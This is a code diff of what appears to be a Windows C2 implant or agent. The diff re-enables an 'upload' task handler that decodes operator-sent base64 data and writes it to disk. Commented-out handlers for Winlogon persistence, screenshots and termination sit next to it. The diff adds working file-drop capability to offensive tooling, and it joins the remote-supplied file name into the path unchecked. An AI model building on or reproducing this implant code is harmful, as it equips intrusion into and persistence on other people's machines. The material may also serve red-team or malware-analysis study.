@@ -164,8 +164,8 @@ string base64_decode(const string& in) {
     return out;
 }
 
-json cmd_upload(const json& task) {
-    json result = json::array(); 
+void cmd_upload(const json& task, json *result) {
+    // json result = json::array(); 
     json sub_result;
 
     sub_result["command"] = "upload";
@@ -175,9 +175,9 @@ json cmd_upload(const json& task) {
     task_data["task_id"] = task["task_id"];
     task_data["output"] = sub_result.dump();
 
-    result.push_back(task_data); 
+    result->push_back(task_data); 
 
-    return result;
+    // return result;
 }
 
 // json cmd_screenshot(const json& task) {
@@ -986,31 +986,31 @@ DWORD WINAPI main_agent(LPVOID lpParam)
             // {
                 //     send_request(config, beat, nullptr, cmd_persis_winlogon(j["tasks"][0]));
                 // }
-                // else if (command == "upload")
-                // {
-                    //     char cwd[MAX_PATH]; 
-                    //     GetCurrentDirectoryA(MAX_PATH, cwd);
-                    //     string target_dir = cwd;
-                    //     target_dir += "\\uploads";
-                    
-                    //     string file_name = j["tasks"][0]["dst"];
-                    //     string final_path = target_dir + "\\" + file_name;
-                    //     string base64_content = j["tasks"][0]["bytes"];
+            else if (command == "upload")
+            {
+                char cwd[MAX_PATH]; 
+                GetCurrentDirectoryA(MAX_PATH, cwd);
+                string target_dir = cwd;
+                target_dir += "\\uploads";
+            
+                string file_name = j["tasks"][0]["dst"];
+                string final_path = target_dir + "\\" + file_name;
+                string base64_content = j["tasks"][0]["bytes"];
 
-                    //     string decoded_bytes = base64_decode(base64_content);
-                    
-                    //     fs::create_directories(target_dir);
-                    //     ofstream outfile(final_path, ios::binary);
-                    //     if (!outfile.is_open()) {
-                        //         cout << "Error: Cannot create file at " << final_path << endl;
-                        //     } else {
-                            //         outfile.write(reinterpret_cast<const char*>(decoded_bytes.data()), decoded_bytes.size());
-            //         outfile.close();
+                string decoded_bytes = base64_decode(base64_content);
+            
+                fs::create_directories(target_dir);
+                ofstream outfile(final_path, ios::binary);
+                if (!outfile.is_open()) {
+                    cout << "Error: Cannot create file at " << final_path << endl;
+                } else {
+                    outfile.write(reinterpret_cast<const char*>(decoded_bytes.data()), decoded_bytes.size());
+                }
+                outfile.close();
 
-            //         cout << "Successful, file was uploaded at : " << final_path << endl;
-            //         send_request(config, beat, nullptr, cmd_upload(j["tasks"][0]));
-            //     }
-            // }
+                cout << "Successful, file was uploaded at : " << final_path << endl;
+                cmd_upload(j["tasks"][0], &result);
+            }
             // else if (command == "terminate")
             // {
             //     send_request(config, beat, nullptr, cmd_terminate(j["tasks"][0]));
